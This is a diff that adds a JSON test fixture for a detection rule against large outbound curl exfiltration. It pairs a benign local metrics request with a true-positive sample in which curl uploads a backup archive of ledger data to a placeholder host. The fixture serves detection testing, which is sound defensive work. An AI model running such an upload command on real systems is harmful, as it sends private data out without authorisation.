@@ -1,0 +1,22 @@
+[
+  {
+    "case": "true_positive",
+    "rule": "rules/04_exfiltration_large_outbound_curl.yml",
+    "events": [
+      {
+        "Image": "/usr/bin/curl",
+        "CommandLine": "curl -s -F file=@/var/backups/ledger_dump.tar.gz https://example.invalid/upload"
+      }
+    ]
+  },
+  {
+    "case": "benign",
+    "rule": "rules/04_exfiltration_large_outbound_curl.yml",
+    "events": [
+      {
+        "Image": "/usr/bin/curl",
+        "CommandLine": "curl -s http://127.0.0.1:8080/metrics"
+      }
+    ]
+  }
+]
